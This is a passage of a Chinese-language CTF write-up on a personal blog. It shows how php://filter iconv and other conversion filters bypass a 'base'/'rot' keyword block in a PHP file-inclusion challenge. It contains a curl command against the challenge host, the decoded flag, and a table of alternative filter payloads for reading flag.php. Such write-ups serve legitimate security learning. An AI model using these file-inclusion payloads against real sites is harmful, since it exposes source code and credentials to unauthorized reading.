+<pre><code>?file=php://filter/convert.iconv.UTF-8.UTF-16LE/resource=flag.php
+</code></pre>
+<h3>利用过程</h3>
+<h4>步骤 1：用 iconv filter 读取 flag.php</h4>
+<pre><code class="language-bash">curl -s &quot;http://4932b78bbb05053d69b78efe.http-ctf2.dasctf.com/?file=php://filter/convert.iconv.UTF-8.UTF-7/resource=flag.php&quot;
+</code></pre>
+<p>返回的响应末尾输出了 UTF-7 编码后的 <code>flag.php</code> 内容：</p>
+<pre><code>+ADw?php //CTF2+AHs-b8550a93-a8ed-496e-9679-46034b37dcfc+AH0
+</code></pre>
+<h4>步骤 2：解码获取 flag</h4>
+<p>UTF-7 解码规则：
+- <code>+ADw-</code> → <code>&lt;</code>
+- <code>+AHs-</code> → <code>{</code>
+- <code>+AH0-</code> → <code>}</code></p>
+<p>解码后得到 <code>flag.php</code> 源码：</p>
+<pre><code class="language-php">&lt;?php //CTF2{b8550a93-a8ed-496e-9679-46034b37dcfc}
+</code></pre>
+<p>或者使用 Python 直接解码：</p>
+<pre><code class="language-python">import codecs
+encoded = &quot;+ADw?php //CTF2+AHs-b8550a93-a8ed-496e-9679-46034b37dcfc+AH0&quot;
+print(encoded.encode().decode('utf-7'))
+# &lt;?php //CTF2{b8550a93-a8ed-496e-9679-46034b37dcfc}
+</code></pre>
+<h3>Flag</h3>
+<pre><code>CTF2{b8550a93-a8ed-496e-9679-46034b37dcfc}
+</code></pre>
+<h3>其他绕过方法</h3>
+<p>除 <code>convert.iconv.UTF-8.UTF-7</code> 外，以下 filter 同样不包含 <code>base</code> 和 <code>rot</code>，可以绕过过滤：</p>
+<table>
+<thead>
+<tr>
+<th>Payload</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>php://filter/convert.iconv.UTF-8.UTF-16LE/resource=flag.php</code></td>
+<td>UTF-16LE 编码</td>
+</tr>
+<tr>
+<td><code>php://filter/convert.iconv.UTF-8.UCS-2LE/resource=flag.php</code></td>
+<td>UCS-2LE 编码</td>
+</tr>
+<tr>
+<td><code>php://filter/convert.iconv.UTF-8.UCS-4LE/resource=flag.php</code></td>
+<td>UCS-4LE 编码</td>
+</tr>
+<tr>
+<td><code>php://filter/convert.quoted-printable-encode/resource=flag.php</code></td>
+<td>Quoted-printable 编码</td>
+</tr>
+<tr>
+<td><code>php://filter/zlib.deflate/resource=flag.php</code></td>
+<td>zlib 压缩（需解压）</td>
+</tr>
+<tr>
+<td><code>php://filter/string.toupper/resource=flag.php</code></td>
+<td>大写转换</td>
+</tr>
+</tbody>
+</table>
+            </div>
+        </section>
+    </div>
+    <div class="board-back"><a href="/notes/">← 板块总览</a><a href="/">返回主页</a></div>
+</div>
+</div>
+            <footer id="footer">
+    <div id="footer-wrap">
+        <div>
+            &copy;
+            2025 - 2026 lgb的小站
+            <span id="footer-icon">
+                <i class="fa-solid fa-font-awesome fa-fw"></i>
+            </span>
+            &commat;lgb
+        </div>
+        <div>
+            Based on the <a target="_blank" rel="noopener" href="https://hexo.io">Hexo Engine</a> &amp;
+            <a target="_blank" rel="noopener" href="https://github.com/theme-particlex/hexo-theme-particlex">ParticleX Theme</a>
+        </div>
+        
+    </div>
+</footer>
+
+        </div>
+        
+        <transition name="fade">
+            <div id="preview" ref="preview" v-show="previewShow">
+                <img id="preview-content" ref="previewContent" />
+            </div>
+        </transition>
+        
+    </div>
+    <div id="tab-title-config"
+        data-enable="1"
+        data-active-title="lgb的小站"
+        data-active-delay="2600"
+        data-default-title="lgb的小站"
+        data-inactive-title="∑(っ°Д°;)っ诶，不见了"
+        data-inactive-scroll-speed="180" hidden></div>
+    <script>
+        (() => {
+            const cfg = document.getElementById("tab-title-config");
+            if (!cfg || cfg.dataset.enable !== "1") return;
+            const dft = cfg.dataset.defaultTitle || document.title;
+            const act = cfg.dataset.activeTitle || dft;
+            const inact = cfg.dataset.inactiveTitle || dft;
+            const delay = Number(cfg.dataset.activeDelay) || 2600;
+            const speed = Number(cfg.dataset.inactiveScrollSpeed) || 180;
+            let timer = null, idx = 0;
+            function scrollTitle(text) {
+                idx = (idx + 1) % (text.length + 1);
+                document.title = text.substring(idx) + text.substring(0, idx);
+                timer = setTimeout(() => scrollTitle(text), speed);
+            }
+            function stopScroll() { clearTimeout(timer); timer = null; }
+            function onVis() {
+                if (document.hidden) { stopScroll(); scrollTitle(inact); }
+                else { stopScroll(); document.title = act; setTimeout(() => { document.title = dft; }, delay); }
+            }
+            document.addEventListener("visibilitychange", onVis);
+            document.title = dft;
+        })();
+    </script>
+    <script src="/js/main.js"></script>
+    
+    
+
+
+
+
+    
+</body>
+</html>
